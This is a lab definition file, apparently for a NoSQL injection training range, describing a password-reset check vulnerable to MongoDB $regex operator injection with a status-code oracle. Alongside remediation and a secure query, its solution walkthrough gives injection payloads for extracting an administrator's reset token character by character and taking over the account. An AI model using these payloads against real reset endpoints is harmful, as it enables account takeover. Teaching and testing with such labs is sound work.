@@ -1,0 +1,77 @@
+# BLIND-01: Valid link or not. Lab data for the NoSQLi Range academy.
+id: BLIND-01
+order: 9
+title: Valid link or not
+category: blind
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-640]
+summary: The reset page checks its link with an API that answers only 204 or 404, and the check accepts operators.
+scenario: >-
+  After the last incident the team fixed the endpoint that changes passwords: it now insists on string values. The
+  reset page still calls a small API on load to decide whether to show the form or "This link has expired".
+objective: Reset the administrator's password with the real token and sign in as the administrator.
+application:
+  feature: Reset link check
+  route: POST /api/account/recovery/verify
+  vulnerable_parameter: token (JSON)
+  other_parameters: []
+  query_context: Equality value in countDocuments(); the response is 204 or 404 with an empty body
+  start: /account/recover
+query:
+  vulnerable: |-
+    db.users.countDocuments({ "recovery.token": { $regex: "^k3" }, "recovery.expiresAt": { $gt: ISODate("…") } }, { limit: 1 })
+  secure: |-
+    db.users.countDocuments({ $or: [{ "recovery.tokenHash": { $eq: "<sha256>" } }, { "recovery.token": { $eq: "<token>" } }],
+                              "recovery.expiresAt": { $gt: ISODate("…") } }, { limit: 1 })   // after a schema check
+learning_objectives:
+  - Extract a secret when the only feedback is an HTTP status.
+  - See why storing reset tokens in plain text makes them extractable.
+prerequisites:
+  - BOOL-01.
+accounts:
+  - {username: (none), password: (none), role: Guest visitor}
+completion:
+  rule: session_created
+  condition: An administrator session after a password reset that used the exact extracted token.
+  evidence: The validator checks the password hash changed through recovery and that an administrator session followed.
+reset:
+  procedure: Rebuilds nm2_lab_blind01; any pending reset tokens disappear. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/account.js (region NM2:BLIND-01 secure, verifyRecoveryToken)
+  summary: A JSON schema requires a token string; it is compared with $eq. The patched build stores only a hash of a 32-byte token.
+code:
+  region: NM2:BLIND-01
+  vulnerable: services/shop/src/vulnerable/blind01-recovery-verify.js
+  secure: services/shop/src/features/account.js
+source_to_sink:
+  - "Source: the JSON body of POST /api/account/recovery/verify."
+  - "Sink: db.users.countDocuments({ 'recovery.token': <token>, 'recovery.expiresAt': { $gt: now } })."
+  - "Observed: HTTP 204 when at least one pending token matched, 404 otherwise."
+root_cause: The same operator injection as a lookup, with only a status code as feedback; tokens stored in plain text can be matched by pattern.
+remediation:
+  - Validate with a schema; compare a hash of the token with $eq.
+  - Store reset tokens hashed, single use, short-lived; rate-limit the check.
+  - Verify the token only when the new password is submitted.
+hints:
+  - Start a reset for the administrator first; tokens only exist while a reset is pending.
+  - 'What does {"token": {"$regex": "^"}} answer?'
+  - Tokens are 20 characters from a–z and 0–9.
+solution:
+  walkthrough:
+    - text: Request a reset link for {admin_email}.
+    - text: 'Probe the check:'
+      code: 'POST /api/account/recovery/verify  {"token": {"$regex": "^"}}   → 204'
+    - text: 'Extract the token character by character with character classes, for example:'
+      code: '{"token": {"$regex": "^k3[a-m]"}}'
+    - text: 'About 120 requests later you have the 20-character token. Complete the reset with it (strings only on that endpoint):'
+      code: '{"email": "{admin_email}", "token": "<token>", "newPassword": "Takeover-Pass-2026!"}'
+    - text: Sign in as {admin_email} with the new password. The lab is solved.
+database_notes: >-
+  countDocuments() with { limit: 1 } stops at the first match, so the oracle is cheap. Anchored $regex patterns
+  are case-sensitive unless you pass the i option.
+regression_test: tests/e2e/test_labs.py::test_exploit[BLIND-01-vulnerable]
